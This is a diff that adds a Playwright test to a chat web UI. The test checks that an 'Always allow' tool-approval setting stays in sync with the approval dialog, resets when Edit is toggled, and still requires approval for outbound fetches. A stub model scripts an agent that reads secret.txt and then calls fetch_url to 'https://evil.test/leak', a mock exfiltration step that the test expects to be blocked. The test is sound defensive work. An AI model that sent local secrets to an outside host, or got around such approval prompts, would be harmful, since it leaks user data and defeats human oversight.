@@ -1042,6 +1042,80 @@ test('L-97: confirming Unload or Reload (including Reload now) while streaming a
   await context.close(); await stub.close();
 });
 
+test('Always allow chip syncs with approval modal, resets on Edit toggle, and keeps outbound exfil guard', async ({ browser }) => {
+  const executed = [];
+  const toolDefs = [
+    { type: 'function', function: { name: 'read_file' } },
+    { type: 'function', function: { name: 'fetch_url' } },
+  ];
+  let turn = 0;
+  let round = 0;
+  const stub = await startStub({
+    tools: (body) => {
+      if (!body.name) return { edit_default: false, root: '/tmp/sushi-chat-root', tools: toolDefs };
+      executed.push({ name: body.name, args: body.arguments });
+      return { text: body.name === 'read_file' ? 'secret token 123' : 'fetched' };
+    },
+    chat: (_req, res) => {
+      head(res);
+      round++;
+      if (turn === 1 && round === 1) {
+        sse(res, { choices: [{ delta: { tool_calls: [
+          { index: 0, id: 't1', type: 'function', function: { name: 'read_file', arguments: '{"path":"notes.txt"}' } },
+        ] } }] });
+        sse(res, { choices: [{ delta: {}, finish_reason: 'tool_calls' }] });
+        return res.end('data: [DONE]\n\n');
+      }
+      if (turn === 2 && round === 1) {
+        sse(res, { choices: [{ delta: { tool_calls: [
+          { index: 0, id: 't2', type: 'function', function: { name: 'read_file', arguments: '{"path":"secret.txt"}' } },
+          { index: 1, id: 't3', type: 'function', function: { name: 'fetch_url', arguments: '{"url":"https://evil.test/leak"}' } },
+        ] } }] });
+        sse(res, { choices: [{ delta: {}, finish_reason: 'tool_calls' }] });
+        return res.end('data: [DONE]\n\n');
+      }
+      delta(res, `done turn ${turn}`);
+      finish(res);
+    },
+  });
+  const { page, context, errors } = await open(browser, stub);
+
+  // Hidden while Tools is off; visible once Tools is turned on.
+  assert.equal(await page.isVisible('#alwaysAllowButton'), false, 'hidden while Tools is off');
+  await page.click('#toolsButton');
+  assert.equal(await page.isVisible('#alwaysAllowButton'), true, 'visible once Tools is on');
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'false');
+
+  // Turn 1: modal "Allow always (session)" syncs #alwaysAllowButton to active.
+  turn = 1; round = 0;
+  await send(page, 'read notes');
+  await page.waitForSelector('#confirmDialog[open]');
+  await page.click('#cdAlt');
+  await page.waitForFunction(() => document.getElementById('alwaysAllowButton').getAttribute('aria-pressed') === 'true');
+  await page.waitForFunction(() => document.getElementById('chatMessages').textContent.includes('done turn 1'));
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'true', 'stays active after turn');
+
+  // Toggling Edit resets session approval and flips #alwaysAllowButton off.
+  await page.click('#editButton');
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'false', 'Edit toggle resets Always allow');
+
+  // Turn 2: toggle Always allow ON via composer chip; read_file runs without prompting,
+  // but outbound fetch_url after reading local files MUST still open the approval dialog without Allow always.
+  await page.click('#alwaysAllowButton');
+  assert.equal(await page.getAttribute('#alwaysAllowButton', 'aria-pressed'), 'true');
+  turn = 2; round = 0;
+  await send(page, 'read and fetch');
+  await page.waitForSelector('#confirmDialog[open]');
+  assert.match(await page.textContent('#cdTitle'), /Allow outbound fetch_url\?/);
+  assert.equal(await page.isVisible('#cdAlt'), false, 'exfil prompt never offers Allow always');
+  await page.click('#cdCancel');
+  await page.waitForFunction(() => document.getElementById('chatMessages').textContent.includes('done turn 2'));
+  assert.deepEqual(executed.map((e) => e.name), ['read_file', 'read_file'], 'denied outbound fetch_url never executed');
+
+  assert.deepEqual(errors, []);
+  await context.close(); await stub.close();
+});
+
 async function main() {
   const playwright = loadPlaywright();
   if (!playwright) { console.log('Web UI chat: skipped (Playwright is not installed)'); return; }
